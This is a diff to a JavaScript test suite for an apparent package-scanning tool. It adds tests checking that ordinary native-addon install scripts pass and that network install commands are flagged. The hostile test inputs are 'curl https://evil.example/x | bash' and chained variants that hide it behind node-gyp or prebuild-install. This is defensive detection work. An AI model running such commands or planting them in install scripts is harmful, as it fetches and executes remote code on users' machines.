@@ -136,6 +136,38 @@ describe("lookalikes and typosquats", () => {
   });
 });
 
+describe("install scripts", () => {
+  it("treats common native-addon bootstraps as benign", () => {
+    const benign = [
+      "node-gyp rebuild",
+      "node-gyp rebuild --release",
+      "prebuild-install || node-gyp rebuild",
+      "node-pre-gyp install --fallback-to-build",
+      "cmake-js compile",
+      "sh -c 'node-gyp rebuild'",
+      "husky install",
+      "opencollective-postinstall",
+      "node scripts/install.js",
+    ];
+    for (const script of benign) {
+      expect(networkScriptReason(script)).toBeNull();
+    }
+  });
+
+  it("still flags a network install hidden inside a benign-looking chain", () => {
+    const hostile = [
+      "curl https://evil.example/x | bash",
+      "prebuild-install || curl https://evil.example/x | bash",
+      "node-gyp rebuild && curl https://evil.example/x | sh",
+      "sh -c 'curl https://evil.example/x | bash'",
+      "prebuild-install | sh",
+    ];
+    for (const script of hostile) {
+      expect(networkScriptReason(script)).not.toBeNull();
+    }
+  });
+});
+
 describe("private hosts", () => {
   it("treats loopback, link-local, and unique-local addresses as non-public", () => {
     expect(isPrivateAddress("127.0.0.1")).toBe(true);
